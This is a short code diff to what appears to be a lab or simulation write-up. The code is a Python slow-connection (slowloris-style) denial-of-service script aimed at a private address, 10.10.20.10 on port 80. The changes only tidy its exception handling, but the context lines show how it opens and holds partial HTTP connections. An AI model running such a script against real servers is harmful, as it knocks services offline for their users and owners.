@@ -155,6 +155,7 @@ echo "[*] Simulation complete"
 import socket
 import time
 import threading
+import sys
 
 TARGET = "10.10.20.10"
 PORT = 80
@@ -172,7 +173,8 @@ def create_slow_connection():
         s.send(f"Host: {TARGET}\r\n".encode())
         sockets.append(s)
         return s
-    except Exception:
+    except OSError as exc:
+        print(f"[warn] could not open connection: {exc!r}", file=sys.stderr)
         return None
 
 def keep_alive():
@@ -203,8 +205,8 @@ except KeyboardInterrupt:
     for s in sockets:
         try:
             s.close()
-        except Exception:
-            pass
+        except OSError:
+            pass  # intentionally ignored: teardown of an already-dead socket
     print("[*] Cleanup complete")
 ```
 
